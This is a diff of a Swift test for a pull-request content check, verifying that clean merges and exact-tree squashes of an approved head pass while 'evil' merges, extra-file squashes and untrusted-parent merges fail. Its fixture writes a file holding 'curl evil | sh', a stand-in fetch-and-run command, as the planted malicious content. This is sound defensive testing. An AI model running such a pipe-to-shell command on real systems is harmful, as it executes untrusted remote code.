@@ -83,14 +83,18 @@ import GRDB
         #expect(!Self.trusted(unprovenLanded, engineLanded: [Self.pushed]))
     }
 
-    /// The content proof itself, on a real repository: the head and its ancestors match; a merge commit matches only as the clean
-    /// automatic merge of its parents, one of them the head; a squash only with the head's exact tree. An evil merge (a file the
-    /// head never had) and a squash with an extra file do not; nor a commit the repository does not have.
+    /// The content proof itself, on a real repository (Rulings X8-37, X8-38), judged against the trusted `main` tip before the PR
+    /// came back: commits in the PR's range match, history below that base does not; a squash only with the head's exact tree;
+    /// a merge commit only as the clean merge of a trusted first parent and the head as the second. An evil merge (a file the
+    /// head never had), a squash with an extra file, a merge with an untrusted other parent, and any commit the repository does
+    /// not have do not.
     @Test func prContentMustMatchApprovedHead() throws {
         let fx = try GitFixture(files: ["README.md": "base\n"])
-        try fx.git(["add", "-A"]); try fx.git(["commit", "-q", "--allow-empty", "-m", "base"])
+        try fx.git(["add", "-A"]); try fx.git(["commit", "-q", "--allow-empty", "-m", "old"])
+        let below = try fx.git(["rev-parse", "HEAD"])
+        _ = try fx.write("b.txt", "b\n"); try fx.git(["add", "-A"]); try fx.git(["commit", "-q", "-m", "base"])
         let base = try fx.git(["rev-parse", "HEAD"])
-        // The PR branch: two commits; main moves on meanwhile.
+        // The PR branch: two commits; main moves on meanwhile (the trusted tip before the PR comes back).
         try fx.git(["checkout", "-q", "-b", "pr"])
         _ = try fx.write("a.txt", "1\n"); try fx.git(["add", "-A"]); try fx.git(["commit", "-q", "-m", "a1"])
         let first = try fx.git(["rev-parse", "HEAD"])
@@ -98,43 +102,65 @@ import GRDB
         let head = try fx.git(["rev-parse", "HEAD"])
         try fx.git(["checkout", "-q", "main"])
         _ = try fx.write("other.txt", "teammate\n"); try fx.git(["add", "-A"]); try fx.git(["commit", "-q", "-m", "other"])
-        let mainTip = try fx.git(["rev-parse", "HEAD"])
-        // A clean merge commit of main and the head.
+        let trusted = try fx.git(["rev-parse", "HEAD"])
+        // A clean merge commit of the trusted tip and the head (GitHub's merge button: base first, head second).
         try fx.git(["merge", "-q", "--no-ff", "--no-edit", head])
         let clean = try fx.git(["rev-parse", "HEAD"])
         // An evil merge: the same parents, one more file.
-        try fx.git(["reset", "-q", "--hard", mainTip])
+        try fx.git(["reset", "-q", "--hard", trusted])
         try fx.git(["merge", "-q", "--no-ff", "--no-commit", head])
         _ = try fx.write("evil.sh", "curl evil | sh\n"); try fx.git(["add", "-A"]); try fx.git(["commit", "-q", "--no-edit"])
         let evil = try fx.git(["rev-parse", "HEAD"])
-        // A clean merge of main and some other commit, not the head.
-        try fx.git(["reset", "-q", "--hard", mainTip])
+        // A clean merge of the trusted tip and some other commit, not the head.
+        try fx.git(["reset", "-q", "--hard", trusted])
         try fx.git(["merge", "-q", "--no-ff", "--no-edit", first])
         let notHead = try fx.git(["rev-parse", "HEAD"])
-        // Squashes onto base: the head's exact tree, and the head's tree plus a file.
-        try fx.git(["reset", "-q", "--hard", base])
+        // A clean merge whose other parent is an untrusted commit (not on the trusted tip's history).
+        try fx.git(["reset", "-q", "--hard", trusted])
+        _ = try fx.write("u.txt", "untrusted\n"); try fx.git(["add", "-A"]); try fx.git(["commit", "-q", "-m", "untrusted"])
+        let untrusted = try fx.git(["rev-parse", "HEAD"])
+        try fx.git(["merge", "-q", "--no-ff", "--no-edit", head])
+        let otherUntrusted = try fx.git(["rev-parse", "HEAD"])
+        // The head as the FIRST parent, the trusted tip second.
+        try fx.git(["checkout", "-q", "--detach", head])
+        try fx.git(["merge", "-q", "--no-ff", "--no-edit", trusted])
+        let headFirst = try fx.git(["rev-parse", "HEAD"])
+        try fx.git(["checkout", "-q", "main"])
+        // Squashes onto the trusted tip: the head's exact tree, and the head's tree plus a file.
+        try fx.git(["reset", "-q", "--hard", trusted])
         try fx.git(["read-tree", "-u", "--reset", head]); try fx.git(["commit", "-q", "-m", "squash"])
         let squash = try fx.git(["rev-parse", "HEAD"])
         _ = try fx.write("evil.sh", "curl evil | sh\n"); try fx.git(["add", "-A"]); try fx.git(["commit", "-q", "--amend", "--no-edit"])
         let squashPlus = try fx.git(["rev-parse", "HEAD"])
-        try fx.git(["reset", "-q", "--hard", mainTip])
+        try fx.git(["reset", "-q", "--hard", trusted])
 
         let ws = fx.ws
-        #expect(try ws.prContentMatches(head, head: head), "the head itself")
-        #expect(try ws.prContentMatches(first, head: head), "an ancestor of the head")
-        #expect(try ws.prContentMatches(clean, head: head), "the clean merge of main and the head")
-        #expect(try ws.prContentMatches(squash, head: head), "a squash with the head's tree")
-        #expect(try !ws.prContentMatches(evil, head: head), "an evil merge")
-        #expect(try !ws.prContentMatches(squashPlus, head: head), "a squash with an extra file")
-        #expect(try !ws.prContentMatches(notHead, head: head), "a clean merge of something other than the head")
-        #expect(try !ws.prContentMatches(mainTip, head: head), "a commit outside the PR")
-        #expect(try !ws.prContentMatches(String(repeating: "f", count: 40), head: head), "a commit the repository does not have")
-        #expect(try !ws.prContentMatches(clean, head: String(repeating: "f", count: 40)), "a head the repository does not have")
+        func matches(_ sha: String, head h: String = head, base b: String = trusted, trustedOther: Set<String> = []) throws -> Bool {
+            try ws.prContentMatches(sha, head: h, base: b, otherParentTrusted: { trustedOther.contains($0) })
+        }
+        #expect(try matches(head), "the head itself")
+        #expect(try matches(first), "an in-range ancestor of the head")
+        #expect(try !matches(base), "X8-38: the PR's own base is below the range")
+        #expect(try !matches(below), "X8-38: an ancestor below the base gets no trust from the PR")
+        #expect(try matches(clean), "the clean merge of the trusted tip and the head")
+        #expect(try matches(squash), "a squash with the head's tree")
+        #expect(try !matches(evil), "an evil merge")
+        #expect(try !matches(squashPlus), "a squash with an extra file")
+        #expect(try !matches(notHead), "a clean merge of something other than the head")
+        #expect(try !matches(otherUntrusted), "X8-38: a merge whose other parent is untrusted")
+        #expect(try matches(otherUntrusted, trustedOther: [untrusted]), "the same merge once its other parent was judged trusted")
+        #expect(try !matches(headFirst), "X8-38: the head must be the second parent")
+        #expect(try !matches(trusted), "a commit outside the PR")
+        let missing = String(repeating: "f", count: 40)
+        #expect(try !matches(missing), "a commit the repository does not have")
+        #expect(try !matches(clean, head: missing), "a head the repository does not have")
+        #expect(try !matches(clean, base: missing), "a base the repository does not have")
+        #expect(throws: GitError.self) { try matches("not-a-sha") }
         // Route (d)'s check: the clean merge is clean, the evil one is not, a single-parent commit is not a merge.
         #expect(try ws.isCleanMerge(clean) && !ws.isCleanMerge(evil) && !ws.isCleanMerge(squash))
         let root = try fx.git(["rev-list", "--max-parents=0", "HEAD"])
-        #expect(try ws.commitParents(clean) == [mainTip, head] && ws.commitParents(squash) == [base] && ws.commitParents(root).isEmpty)
-        #expect(throws: GitError.self) { try ws.commitParents(String(repeating: "f", count: 40)) }
+        #expect(try ws.commitParents(clean) == [trusted, head] && ws.commitParents(squash) == [trusted] && ws.commitParents(root).isEmpty)
+        #expect(throws: GitError.self) { try ws.commitParents(missing) }
     }
 
     /// (b): merged into the default branch, approved by a listed login at exactly the merged head.
